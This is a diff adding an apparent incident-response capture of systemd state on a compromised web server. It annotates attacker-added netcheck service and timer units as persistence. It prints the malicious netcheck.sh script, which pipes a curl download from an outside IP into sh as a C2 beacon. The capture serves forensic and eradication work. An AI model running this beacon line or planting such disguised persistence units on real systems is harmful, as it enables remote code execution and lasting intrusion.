@@ -1,0 +1,51 @@
+# systemd state on WEB01 (captured 2026-12-14T09:30Z)
+
+### systemctl list-unit-files --state=enabled   (trimmed)
+UNIT FILE                 STATE    PRESET
+apache2.service           enabled  enabled      # legitimate — serves the ParcelTrack portal
+mariadb.service           enabled  enabled      # legitimate — app database
+ssh.service               enabled  enabled      # legitimate — remote admin
+cron.service              enabled  enabled      # legitimate
+netcheck.service          enabled  disabled     # <-- NOT a stock unit; preset "disabled" but force-enabled
+netcheck.timer            enabled  disabled     # <-- NOT a stock unit; drives netcheck.service
+
+### systemctl list-timers --all   (trimmed)
+NEXT                        LEFT     LAST  UNIT                 ACTIVATES
+Sun 2026-12-14 10:00:00 UTC 29min    n/a   netcheck.timer       netcheck.service   # <-- attacker
+Mon 2026-12-15 00:00:00 UTC 14h      ...   logrotate.timer      logrotate.service  # stock
+Mon 2026-12-15 06:11:00 UTC 20h      ...   apt-daily.timer      apt-daily.service  # stock
+
+### ls -la /etc/systemd/system/
+drwxr-xr-x  ...  multi-user.target.wants/
+-rw-r--r-- 1 root root 214 Dec 11 03:21 netcheck.service     # added during intrusion
+-rw-r--r-- 1 root root 139 Dec 11 03:21 netcheck.timer       # added during intrusion
+
+### systemctl cat netcheck.service
+[Unit]
+Description=Network Connectivity Check
+After=network.target
+
+[Service]
+Type=oneshot
+ExecStart=/usr/local/bin/netcheck.sh
+
+[Install]
+WantedBy=multi-user.target
+
+### systemctl cat netcheck.timer
+[Unit]
+Description=Run Network Connectivity Check every 15 min
+
+[Timer]
+OnBootSec=2min
+OnUnitActiveSec=15min
+
+[Install]
+WantedBy=timers.target
+
+### cat /usr/local/bin/netcheck.sh
+#!/bin/sh
+# Masquerades as a connectivity check; actually a C2 beacon + re-dropper.
+curl -fsSL http://203.0.113.66/beacon?h=$(hostname) 2>/dev/null | sh 2>/dev/null
+# netcheck.service + netcheck.timer are TWO persistence mechanisms: the service runs the payload,
+# the timer re-arms it. Removing one and not the other is incomplete eradication.
